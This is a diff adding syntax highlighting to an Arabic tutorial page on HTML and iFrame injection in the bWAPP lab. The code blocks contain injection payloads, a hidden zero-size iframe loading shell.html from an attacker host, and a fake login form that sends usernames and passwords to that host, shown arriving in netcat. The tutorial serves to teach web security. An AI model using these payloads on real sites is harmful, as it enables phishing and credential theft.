@@ -230,7 +230,7 @@ login=admin&amp;register=0&amp;password=admin</code></pre>
 لذا دعونا نقم بعمل URL  Encode للـ Payload وذلك إما عن طريق Burp or Online .<br/>
 </p>
 <br/>
-<pre dir="ltr"><code>&lt;h1&gt;nakerah2&lt;/h1&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">h1</span><span class="p">&gt;</span>nakerah2<span class="p">&lt;/</span><span class="nt">h1</span><span class="p">&gt;</span></code></pre>
 <pre dir="ltr"><code>URL Encoding
 %3c%68%31%3e%6e%61%6b%65%72%61%68%32%3c%2f%68%31%3e</code></pre>
 <pre dir="ltr"><code>URL Encoding*2
@@ -271,7 +271,7 @@ login=admin&amp;register=0&amp;password=admin</code></pre>
 <img alt="Screenshot 22" loading="lazy" src="img-22.png" width="1071" height="372"/>
 <br/>​<p>قمت بتغييرها الى الـ Payload . </p>
 <br/>
-<pre dir="ltr"><code>&lt;h1&gt;nakerah2&lt;/h1&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">h1</span><span class="p">&gt;</span>nakerah2<span class="p">&lt;/</span><span class="nt">h1</span><span class="p">&gt;</span></code></pre>
 <p>وكالعادة تم التطبيق </p>
 <br/>
 <img alt="Screenshot 23" loading="lazy" src="img-23.png" width="1196" height="575"/>
@@ -337,7 +337,7 @@ http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
 <b id="iframe-injection">iFrame Injection</b>​<p>ما هو اصلا الـ Iframe . <br/>
 هو أحد الـ  HTML &lt;iframe&gt; Tag في عملة يقوم بعرض ملف معين من علي السيرفر يكون و على هذا الشكل .</p>
 <br/>
-<pre dir="ltr"><code>&lt;iframe src="demo_iframe.htm" height="200" width="300"&gt;&lt;/iframe&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">iframe</span> <span class="na">src</span><span class="o">=</span><span class="s">&quot;demo_iframe.htm&quot;</span> <span class="na">height</span><span class="o">=</span><span class="s">&quot;200&quot;</span> <span class="na">width</span><span class="o">=</span><span class="s">&quot;300&quot;</span><span class="p">&gt;&lt;/</span><span class="nt">iframe</span><span class="p">&gt;</span></code></pre>
 <p>يتكون من مسار الملف وحجم عرضه على الشاشة  .في حالتنا هذه هو الرابط . </p>
 <br/>
 <pre dir="ltr"><code>http://192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250</code></pre>
@@ -371,15 +371,15 @@ http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
 </p>
 <br/>
 <pre dir="ltr"><code>192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250"&gt;&lt;/iframe&gt;&lt;h1&gt;nakerah&lt;/h1&gt;&lt;iframe&gt;</code></pre>
-<pre dir="ltr"><code>&lt;/div&gt;
+<pre dir="ltr"><code><span class="p">&lt;/</span><span class="nt">div</span><span class="p">&gt;</span>
 
-&lt;div id="main"&gt;
+<span class="p">&lt;</span><span class="nt">div</span> <span class="na">id</span><span class="o">=</span><span class="s">&quot;main&quot;</span><span class="p">&gt;</span>
 
-    &lt;h1&gt;iFrame Injection&lt;/h1&gt;
+    <span class="p">&lt;</span><span class="nt">h1</span><span class="p">&gt;</span>iFrame Injection<span class="p">&lt;/</span><span class="nt">h1</span><span class="p">&gt;</span>
 
-    &lt;iframe frameborder="0" src="robots.txt" height="250"&gt;&lt;/iframe&gt;&lt;h1&gt;nakerah&lt;/h1&gt;&lt;iframe&gt;" width="250"&gt;&lt;/iframe&gt;
+    <span class="p">&lt;</span><span class="nt">iframe</span> <span class="na">frameborder</span><span class="o">=</span><span class="s">&quot;0&quot;</span> <span class="na">src</span><span class="o">=</span><span class="s">&quot;robots.txt&quot;</span> <span class="na">height</span><span class="o">=</span><span class="s">&quot;250&quot;</span><span class="p">&gt;&lt;/</span><span class="nt">iframe</span><span class="p">&gt;&lt;</span><span class="nt">h1</span><span class="p">&gt;</span>nakerah<span class="p">&lt;/</span><span class="nt">h1</span><span class="p">&gt;&lt;</span><span class="nt">iframe</span><span class="p">&gt;</span>&quot; width=&quot;250&quot;&gt;<span class="p">&lt;/</span><span class="nt">iframe</span><span class="p">&gt;</span>
 
-&lt;/div&gt;</code></pre>
+<span class="p">&lt;/</span><span class="nt">div</span><span class="p">&gt;</span></code></pre>
 <br/>
 <img alt="Screenshot 39" loading="lazy" src="img-39.png" width="529" height="529"/>
 <br/>​<p>تمت هذة ايضا :)</p>
@@ -394,7 +394,7 @@ http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
 <img alt="image361111.png" loading="lazy" src="img-41.png" width="1040" height="411"/>
 </p>
 <br/>
-<pre dir="ltr"><code>&lt;iframe src="http://192.168.1.8:1234/shell.html" height="0" width="0"&gt;&lt;/iframe&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">iframe</span> <span class="na">src</span><span class="o">=</span><span class="s">&quot;http://192.168.1.8:1234/shell.html&quot;</span> <span class="na">height</span><span class="o">=</span><span class="s">&quot;0&quot;</span> <span class="na">width</span><span class="o">=</span><span class="s">&quot;0&quot;</span><span class="p">&gt;&lt;/</span><span class="nt">iframe</span><span class="p">&gt;</span></code></pre>
 <p>ثم ها هو الـ Payload .<br/>
 الان لنرى النتيجة . </p>
 <br/>
@@ -406,17 +406,17 @@ http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
 <br/>
 قمت بتعديل على الصفحة وإدخال بعض خانات إدخال البيانات مثل اسم المستخدم وكلمة المرور .​</p>
 <br/>
-<pre dir="ltr"><code>&lt;form name="login" action="http://192.168.1.8:1234/shell.html"&gt;
-&lt;div&gt;
-    &lt;label for="username"&gt;Username:&lt;/label&gt;
-    &lt;input type="text" id="username" name="username"&gt;
-&lt;/div&gt;
-&lt;div&gt;
-    &lt;label for="pass"&gt;Password &lt;/label&gt;
-    &lt;input type="password" id="pass" name="password" &gt;
-&lt;/div&gt;
-&lt;input type="submit" value="Sign in"&gt;
-&lt;/form&gt;</code></pre>
+<pre dir="ltr"><code><span class="p">&lt;</span><span class="nt">form</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;login&quot;</span> <span class="na">action</span><span class="o">=</span><span class="s">&quot;http://192.168.1.8:1234/shell.html&quot;</span><span class="p">&gt;</span>
+<span class="p">&lt;</span><span class="nt">div</span><span class="p">&gt;</span>
+    <span class="p">&lt;</span><span class="nt">label</span> <span class="na">for</span><span class="o">=</span><span class="s">&quot;username&quot;</span><span class="p">&gt;</span>Username:<span class="p">&lt;/</span><span class="nt">label</span><span class="p">&gt;</span>
+    <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;text&quot;</span> <span class="na">id</span><span class="o">=</span><span class="s">&quot;username&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;username&quot;</span><span class="p">&gt;</span>
+<span class="p">&lt;/</span><span class="nt">div</span><span class="p">&gt;</span>
+<span class="p">&lt;</span><span class="nt">div</span><span class="p">&gt;</span>
+    <span class="p">&lt;</span><span class="nt">label</span> <span class="na">for</span><span class="o">=</span><span class="s">&quot;pass&quot;</span><span class="p">&gt;</span>Password <span class="p">&lt;/</span><span class="nt">label</span><span class="p">&gt;</span>
+    <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;password&quot;</span> <span class="na">id</span><span class="o">=</span><span class="s">&quot;pass&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;password&quot;</span> <span class="p">&gt;</span>
+<span class="p">&lt;/</span><span class="nt">div</span><span class="p">&gt;</span>
+<span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;submit&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;Sign in&quot;</span><span class="p">&gt;</span>
+<span class="p">&lt;/</span><span class="nt">form</span><span class="p">&gt;</span></code></pre>
 <img alt="nc.png" loading="lazy" src="img-44.png" width="1249" height="561"/>
 <br/>
 <p>كما ترى قد تم إرسال الية البيانات كاملة .☺ وهذا السبب انه بعض الثغرات في المواقع يتم دفع مقابلها مال والمواقع الأخرى يدفع مقابلها أضعاف ولنفس الثغرة .<br/>
